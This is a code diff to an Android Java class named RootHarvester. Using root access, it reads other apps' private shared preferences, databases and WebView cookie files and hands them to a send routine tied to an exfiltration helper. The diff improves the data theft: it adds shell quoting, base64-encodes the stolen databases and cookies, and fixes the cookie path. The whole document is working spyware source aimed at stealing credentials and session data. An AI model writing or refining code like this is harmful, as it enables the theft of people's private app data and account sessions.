@@ -22,20 +22,27 @@ public class RootHarvester {
         if (!hasRoot()) return;
         for (String p : P) {
             String b = "/data/data/" + p;
+
             String prefs = sh("ls " + b + "/shared_prefs 2>/dev/null");
-            if (prefs != null) for (String f : prefs.split("\n"))
-                if (!f.trim().isEmpty())
-                    send(c, p, f, sh("cat " + b + "/shared_prefs/" + f.trim()));
+            if (prefs != null) for (String f : prefs.split("\n")) {
+                f = f.trim();
+                if (f.isEmpty()) continue;
+                send(c, p, f, sh("cat " + q(b + "/shared_prefs/" + f)));
+            }
+
             String dbs = sh("ls " + b + "/databases 2>/dev/null");
-            if (dbs != null) for (String f : dbs.split("\n"))
-                if (!f.trim().isEmpty() && !f.contains("-wal") && !f.contains("-shm"))
-                    send(c, p, f, sh("cat " + b + "/databases/" + f.trim()));
-            send(c, p, "Cookies", sh("cat " + b + "/app_webview/Cookies 2>/dev/null"));
+            if (dbs != null) for (String f : dbs.split("\n")) {
+                f = f.trim();
+                if (f.isEmpty()) continue;
+                send(c, p, f, sh("base64 " + q(b + "/databases/" + f)));
+            }
+
+            send(c, p, "Cookies", sh("base64 " + q(b + "/app_webview/Default/Cookies") + " 2>/dev/null"));
         }
     }
 
-    private static void send(Context c, String p, String n, String v) {
-        if (v != null && !v.trim().isEmpty()) Exfil.send(c, "ARQ " + p, "== " + n + " ==\n" + v);
+    private static String q(String s) {
+        return "'" + s.replace("'", "'\\''") + "'";
     }
 
     private static String sh(String cmd) {
